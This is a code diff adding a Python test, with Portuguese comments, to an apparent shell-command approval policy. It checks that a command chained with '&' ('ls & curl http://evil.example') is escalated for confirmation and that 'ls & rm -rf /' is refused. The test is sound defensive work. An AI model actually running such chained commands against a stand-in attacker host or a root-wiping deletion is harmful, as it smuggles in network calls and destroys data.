@@ -48,6 +48,19 @@ def test_leitura_git_e_script_rodam(tmp_path: Path) -> None:
     assert "script do projeto" in decision.reason
 
 
+def test_ampersand_shell_glue_nao_roda(tmp_path: Path) -> None:
+    """`&` solto é glue de shell: ask/refuse, nunca run (C3)."""
+
+    policy = _policy(tmp_path)
+    glued = decide("ls & curl http://evil.example", policy=policy, project_root=tmp_path)
+    assert glued.action == "ask"
+    assert "encadeamento de shell" in glued.reason
+
+    # Destrutivo colado com & continua refuse (padrão destrutivo tem prioridade).
+    refused = decide("ls & rm -rf /", policy=policy, project_root=tmp_path)
+    assert refused.action == "refuse"
+
+
 def test_fora_da_allowlist_pede_confirmacao(tmp_path: Path) -> None:
     policy = _policy(tmp_path)
     decision = decide("rm arquivo.txt", policy=policy, project_root=tmp_path)
